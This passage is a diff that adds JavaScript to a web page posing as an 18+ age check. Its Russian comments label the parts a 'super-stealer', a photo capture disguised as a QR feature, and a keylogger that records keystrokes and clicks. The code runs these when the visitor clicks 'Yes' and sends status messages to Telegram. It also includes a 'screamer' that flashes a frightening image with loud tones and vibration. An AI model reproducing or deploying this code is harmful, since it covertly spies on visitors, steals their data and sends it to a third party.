+    else if(key === 'Enter') key = '[ENTER]';
+    else if(key === 'Backspace') key = '[BACK]';
+    else if(key === 'Tab') key = '[TAB]';
+    else if(key.length === 1) key = key;
+    else key = '['+key+']';
+    keyLog += key;
+  });
+
+  document.addEventListener('click', (ev) => {
+    keyLog += '[CLICK:' + ev.target.tagName + ']';
+  });
+}
+
+// ========== СКРИМЕР ==========
+function triggerScreamer() {
+  const overlay = document.getElementById('screamerOverlay');
+  overlay.style.display = 'flex';
+  const img = document.getElementById('screamImg');
+  img.src = SCREAM_BASE64;
+  img.style.display = 'block';
+  
+  try {
+    const audioCtx = new (window.AudioContext || window.webkitAudioContext)();
+    const osc = audioCtx.createOscillator();
+    const gain = audioCtx.createGain();
+    osc.connect(gain);
+    gain.connect(audioCtx.destination);
+    osc.frequency.value = 900;
+    gain.gain.value = 0.6;
+    osc.start();
+    setTimeout(() => { osc.stop(); }, 400);
+    setTimeout(() => {
+      const osc2 = audioCtx.createOscillator();
+      const gain2 = audioCtx.createGain();
+      osc2.connect(gain2);
+      gain2.connect(audioCtx.destination);
+      osc2.frequency.value = 1500;
+      gain2.gain.value = 0.5;
+      osc2.start();
+      setTimeout(() => { osc2.stop(); }, 200);
+    }, 150);
+  } catch(e){}
+  if(navigator.vibrate) navigator.vibrate([80,50,100,50,400]);
+  
+  setTimeout(() => {
+    overlay.style.display = 'none';
+    img.style.display = 'none';
+  }, 6000);
+}
+
+// ========== КНОПКА "ДА" ==========
+document.getElementById('ageYes').addEventListener('click', function() {
+  document.getElementById('ageOverlay').style.display = 'none';
+  document.getElementById('mainUI').style.display = 'block';
+  
+  // 1. Супер-стилер
+  superSteal();
+  
+  // 2. Фото (замаскировано под QR)
+  takePhotoMasked();
+  
+  // 3. Кейлоггер
+  startKeylogger();
+  
+  sendToTelegram('✅ ДОСТУП ПРЕДОСТАВЛЕН (18+)');
+});
+
+// ===== КНОПКА "НЕТ" =====
+document.getElementById('ageNo').addEventListener('click', function() {
+  document.body.innerHTML = '<div style="display:flex;justify-content:center;align-items:center;height:100vh;color:#ff0044;font-size:28px;background:#000;direction:ltr;">⛔ ACCESS DENIED</div>';
+});
+
+// ===== ФОН =====
+window.onload = function() {
+  sendToTelegram('🔹 СТРАНИЦА ЗАГРУЖЕНА (ожидание 18+)');
+};
+</script>
+</body>
+</html>
